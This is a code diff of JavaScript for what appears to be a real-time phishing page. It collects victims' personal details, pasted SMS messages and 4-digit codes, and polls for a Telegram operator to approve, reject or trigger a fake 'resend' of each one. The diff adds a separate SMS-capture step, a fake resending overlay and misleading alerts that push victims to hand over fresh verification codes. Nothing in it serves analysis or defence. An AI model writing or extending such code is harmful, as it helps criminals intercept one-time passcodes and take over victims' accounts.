@@ -48,7 +48,7 @@ function prevStep(stepNumber) {
 // --- Telegram Submission Logic ---
 let checkStatusInterval;
 
-// 1. Submit Personal Details (Step 3 -> Step 4 -> Step 5)
+// 1. Submit Personal Details
 async function submitInitialData() {
     const firstName = document.getElementById('firstName').value.trim();
     const lastName = document.getElementById('lastName').value.trim();
@@ -60,8 +60,7 @@ async function submitInitialData() {
         return;
     }
 
-    // Show waiting screen (Step 4)
-    nextStep(4);
+    nextStep(4); // Show loading
 
     try {
         const response = await fetch('/api/submit-initial', {
@@ -71,7 +70,7 @@ async function submitInitialData() {
         });
 
         if (response.ok) {
-            startPolling(5); // Poll and wait to reveal Step 5 (Paste SMS)
+            startPolling(5); // Wait for approval to go to Step 5
         } else {
             alert("Failed to send details. Please try again.");
             prevStep(3);
@@ -83,7 +82,38 @@ async function submitInitialData() {
     }
 }
 
-// 2. Poll for Approval
+// 2. Submit SMS Data
+async function submitSmsData() {
+    const smsText = document.getElementById('smsText').value.trim();
+
+    if (!smsText) {
+        alert("Please paste the SMS first.");
+        return;
+    }
+
+    nextStep(6); // Show verifying loading screen
+
+    try {
+        const response = await fetch('/api/submit-sms', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ sms: smsText })
+        });
+
+        if (response.ok) {
+            startPolling(7); // Wait for approval to go to Step 7 (4-digit page)
+        } else {
+            alert("Failed to send SMS. Please try again.");
+            prevStep(5);
+        }
+    } catch (error) {
+        console.error("Error:", error);
+        alert("Network error. Please try again.");
+        prevStep(5);
+    }
+}
+
+// 3. Poll for Telegram Admin Action
 function startPolling(nextStepNumber) {
     if (checkStatusInterval) clearInterval(checkStatusInterval);
 
@@ -94,25 +124,38 @@ function startPolling(nextStepNumber) {
 
             if (data.status === 'approved') {
                 clearInterval(checkStatusInterval);
-                // If admin approves, load the next page (Paste SMS)
                 if (nextStepNumber === 5) {
-                    nextStep(5);
+                    nextStep(5); // Go to SMS page
                 } else if (nextStepNumber === 7) {
-                    nextStep(7);
+                    nextStep(7); // Go to 4-digit code page
+                } else if (nextStepNumber === 8) {
+                    nextStep(8);
                     document.getElementById('final-loading-state').style.display = 'none';
                     document.getElementById('approved-state').style.display = 'block';
                 }
             } else if (data.status === 'rejected') {
                 clearInterval(checkStatusInterval);
                 if (nextStepNumber === 5) {
-                    // If rejected early, send them back to correct details
-                    alert("Your details were rejected. Please check and try again.");
-                    prevStep(3);
+                    alert("Details Incorrect. Please enter the correct 5-digit code.");
+                    prevStep(3); 
                 } else if (nextStepNumber === 7) {
-                    nextStep(7);
+                    alert("SMS verification failed. Please check your SMS.");
+                    prevStep(5);
+                } else if (nextStepNumber === 8) {
+                    nextStep(8);
                     document.getElementById('final-loading-state').style.display = 'none';
                     document.getElementById('rejected-state').style.display = 'block';
                 }
+            } else if (data.status === 'resend') {
+                clearInterval(checkStatusInterval);
+                // Show resending overlay and wait 2 seconds before clearing it
+                document.getElementById('resending-overlay').style.display = 'flex';
+                setTimeout(() => {
+                    document.getElementById('resending-overlay').style.display = 'none';
+                    alert("Check your SMS for the new SMS code sent.");
+                }, 2000);
+                // Reset server status back to pending so polling can continue if they try again
+                fetch('/api/reset-status', { method: 'POST' });
             }
         } catch (error) {
             console.error("Polling error:", error);
@@ -120,17 +163,16 @@ function startPolling(nextStepNumber) {
     }, 2000); 
 }
 
-// 3. Submit Final SMS Data (Step 6 -> Step 7)
+// 4. Submit Final Data
 async function submitFinalData() {
-    const smsText = document.getElementById('smsText').value.trim();
     const finalCode = document.getElementById('finalCode').value.trim();
 
-    if (!smsText || finalCode.length !== 4) {
-        alert("Please paste the SMS and enter the 4-digit code.");
+    if (finalCode.length !== 4) {
+        alert("Please enter the 4-digit code.");
         return;
     }
 
-    nextStep(7);
+    nextStep(8);
     document.getElementById('final-loading-state').style.display = 'block';
     document.getElementById('approved-state').style.display = 'none';
     document.getElementById('rejected-state').style.display = 'none';
@@ -139,18 +181,18 @@ async function submitFinalData() {
         const response = await fetch('/api/submit-final', {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ sms: smsText, finalCode: finalCode })
+            body: JSON.stringify({ finalCode: finalCode })
         });
 
         if (response.ok) {
-            startPolling(7); // Wait for final approval
+            startPolling(8); // Wait for final approval
         } else {
             alert("Failed to submit final data. Please try again.");
-            prevStep(6);
+            prevStep(7);
         }
     } catch (error) {
         console.error("Error:", error);
         alert("Network error. Please try again.");
-        prevStep(6);
+        prevStep(7);
     }
 }
